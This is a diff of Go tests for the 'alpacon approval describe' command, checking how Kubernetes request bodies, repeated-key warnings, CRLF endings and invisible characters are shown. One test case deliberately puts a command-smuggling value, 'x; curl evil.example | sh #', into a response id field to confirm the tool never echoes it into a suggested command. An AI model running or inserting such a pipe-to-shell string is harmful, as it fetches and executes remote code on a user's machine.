@@ -776,6 +776,9 @@ func TestApprovalDescribePrintsTheWarningWithoutColor(t *testing.T) {
 
 const kubeApprovalID = "550e8400-e29b-41d4-a716-446655440000"
 
+// saveHint is the line that names --body for the fixture request.
+const saveHint = "Run 'alpacon approval describe " + kubeApprovalID + " --body > FILE' to save the body exactly as sent.\n"
+
 const kubeApprovalFixture = `{
   "id": "550e8400-e29b-41d4-a716-446655440000",
   "request_type": "kube_mutation",
@@ -835,6 +838,7 @@ func TestDescribeKubeRequestRows(t *testing.T) {
 		{"  Query", "dryRun=All&dryRun=Other&fieldValidation=Strict"},
 		{"  Content type", "application/merge-patch+json"},
 		{"  Body kind", "change set (not the object after the change)"},
+		{"  Approval allows", "one run of this exact request"},
 		{"  Grant expires at", localTime(15)},
 		{"  Kube session", "7d0e44e4-906c-4c19-8e8c-6ebb871f9514"},
 	}, rows[heading+1:])
@@ -895,7 +899,10 @@ func TestDescribePartialKubeRequestRows(t *testing.T) {
 			t.Parallel()
 			req := decodeFixture(t, `{"kube_request":`+tt.kube+`}`)
 
-			assert.Equal(t, append([]describeRow{{"Kubernetes request", ""}}, tt.rows...), kubeRequestRows(req.KubeRequest))
+			// No case sends a grant time or session, so the one-run rule ends every table.
+			want := append([]describeRow{{"Kubernetes request", ""}}, tt.rows...)
+			want = append(want, describeRow{"  Approval allows", "one run of this exact request"})
+			assert.Equal(t, want, kubeRequestRows(req.KubeRequest))
 		})
 	}
 }
@@ -931,6 +938,13 @@ func TestApprovalDescribeKubeBody(t *testing.T) {
 		require.NoError(t, err)
 		return fmt.Sprintf(kubeApprovalFixture, encodedBody)
 	}
+	// The fixture asks for fieldValidation=Strict; this drops it so the server default, Warn, applies.
+	const strictQuery = `"fieldValidation":["Strict"], `
+	require.Contains(t, kubeApprovalFixture, strictQuery)
+	responseWithoutStrict := func(body string) string {
+		return strings.Replace(responseWithBody(body), strictQuery, "", 1)
+	}
+	indentedFolded := "{\n  \"metadata\": {\n    \"annotations\": {\n      \"kubectl.kubernetes.io/last-applied-configuration\": \"" + strings.Repeat("x", 257) + "\"\n    }\n  }\n}"
 	body := `{"metadata":{"annotations":{"kubectl.kubernetes.io/last-applied-configuration":"` + strings.Repeat("x", 257) + `"}},"name\n\u001b[31m\u200d":1,"name\n\u001b[31m\u200d":2}` + " \r\n\n"
 	response := responseWithBody(body)
 	nullResponse := fmt.Sprintf(kubeApprovalFixture, "null")
@@ -948,12 +962,12 @@ func TestApprovalDescribeKubeBody(t *testing.T) {
 			check: func(t *testing.T, stdout string) {
 				t.Helper()
 				assert.Contains(t, stdout, "Kubernetes request")
-				assert.Contains(t, stdout, "\n\n"+`Warning: the body repeats the key "name\n\x1b[31m\u200d" in one object; Kubernetes may apply only the last value.`+"\n")
+				assert.Contains(t, stdout, "\n\n"+`Warning: the body repeats the key "name\n\x1b[31m\u200d" in one object; with fieldValidation=Strict, Kubernetes rejects the request.`+"\n")
 				assert.NotContains(t, stdout, "\x1b")
 				assert.NotContains(t, stdout, "\u200d")
-				assert.Contains(t, stdout, fmt.Sprintf("Body (change set, application/merge-patch+json, formatted, folded kubectl.kubernetes.io/last-applied-configuration, %d bytes as sent):\n", len(body)))
+				assert.Contains(t, stdout, fmt.Sprintf("Body (change set, application/merge-patch+json, formatted, CRLF line endings shown as LF, folded kubectl.kubernetes.io/last-applied-configuration, %d bytes as sent):\n", len(body)))
 				assert.Contains(t, stdout, `"<folded: 257 bytes>"`)
-				assert.Contains(t, stdout, "\n}\nRun 'alpacon approval describe "+kubeApprovalID+" --body > FILE' to save the body exactly as sent.\n")
+				assert.Contains(t, stdout, "\n}\n"+saveHint)
 			},
 		},
 		{
@@ -997,7 +1011,15 @@ func TestApprovalDescribeKubeBody(t *testing.T) {
 			check: func(t *testing.T, stdout string) {
 				t.Helper()
 				assert.Equal(t, 5, strings.Count(stdout, "Warning: the body repeats the key "))
-				assert.Contains(t, stdout, "Kubernetes may apply only the last value.\nWarning: and 2 more repeated keys.\nBody (")
+				assert.Contains(t, stdout, "with fieldValidation=Strict, Kubernetes rejects the request.\nWarning: and 2 more repeated keys.\nBody (")
+			},
+		},
+		{
+			name: "repeated key without fieldValidation keeps the last-value warning", response: responseWithoutStrict(`{"a":1,"a":2}`),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "\n\n"+`Warning: the body repeats the key "a" in one object; Kubernetes may apply only the last value.`+"\nBody (")
+				assert.NotContains(t, stdout, "rejects the request")
 			},
 		},
 		{
@@ -1005,9 +1027,93 @@ func TestApprovalDescribeKubeBody(t *testing.T) {
 			check: func(t *testing.T, stdout string) {
 				t.Helper()
 				assert.Contains(t, stdout, "Warning: "+scriptAlteredWarning+"\nBody (")
-				assert.Contains(t, stdout, "bytes as sent):\na: red\n")
+				assert.Contains(t, stdout, "bytes as sent):\na: red\n"+saveHint)
 				assert.NotContains(t, stdout, "\x1b")
 				assert.NotContains(t, stdout, "formatted")
+			},
+		},
+		{
+			name: "yaml with CRLF line endings", response: responseWithBody("spec:\r\n  replicas: 3\r\n"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, CRLF line endings shown as LF, 22 bytes as sent):\nspec:\n  replicas: 3\n"+saveHint)
+				assert.NotContains(t, stdout, scriptAlteredWarning)
+			},
+		},
+		{
+			name: "json with CRLF line endings", response: responseWithBody("{\r\n  \"a\": 1\r\n}\r\n"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, formatted, CRLF line endings shown as LF, 16 bytes as sent):\n{\n  \"a\": 1\n}\n"+saveHint)
+			},
+		},
+		{
+			name: "text without a final newline", response: responseWithBody("spec:\n  replicas: 3"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "bytes as sent):\nspec:\n  replicas: 3\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "byte order mark", response: responseWithBody("\ufeff{\"a\":1}"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Warning: "+scriptAlteredWarning+"\nBody (change set, application/merge-patch+json, 10 bytes as sent):\n{\"a\":1}\n"+saveHint)
+			},
+		},
+		{
+			name: "json already indented", response: responseWithBody("{\n  \"a\": 1\n}"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, 12 bytes as sent):\n{\n  \"a\": 1\n}\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "json already indented with a final newline", response: responseWithBody("{\n  \"a\": 1\n}\n"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, 13 bytes as sent):\n{\n  \"a\": 1\n}\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "json trailing blank lines are trimmed", response: responseWithBody("{\n  \"a\": 1\n}\n\n"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, formatted, 14 bytes as sent):\n{\n  \"a\": 1\n}\n"+saveHint)
+			},
+		},
+		{
+			name: "json already indented with a folded annotation", response: responseWithBody(indentedFolded),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, fmt.Sprintf("Body (change set, application/merge-patch+json, folded kubectl.kubernetes.io/last-applied-configuration, %d bytes as sent):\n", len(indentedFolded)))
+				assert.Contains(t, stdout, `"<folded: 257 bytes>"`+"\n    }\n  }\n}\n"+saveHint)
+			},
+		},
+		{
+			name: "hint names the requested id instead of the response id", response: strings.Replace(responseWithBody(`{"a":1}`), `"id": "`+kubeApprovalID+`",`, `"id": "x; curl evil.example | sh #",`, 1),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, saveHint)
+				assert.NotContains(t, stdout, "approval describe x;")
+			},
+		},
+		{
+			name: "bare json scalar", response: responseWithBody(`"abc"`),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, 5 bytes as sent):\n\"abc\"\n")
+				assert.NotContains(t, stdout, "--body")
+			},
+		},
+		{
+			name: "json already indented with an escaped invisible character", response: responseWithBody("{\n  \"ro\u200dle\": 1\n}"),
+			check: func(t *testing.T, stdout string) {
+				t.Helper()
+				assert.Contains(t, stdout, "Body (change set, application/merge-patch+json, invisible characters escaped, 18 bytes as sent):\n{\n  \"ro\\u200dle\": 1\n}\n"+saveHint)
 			},
 		},
 		{
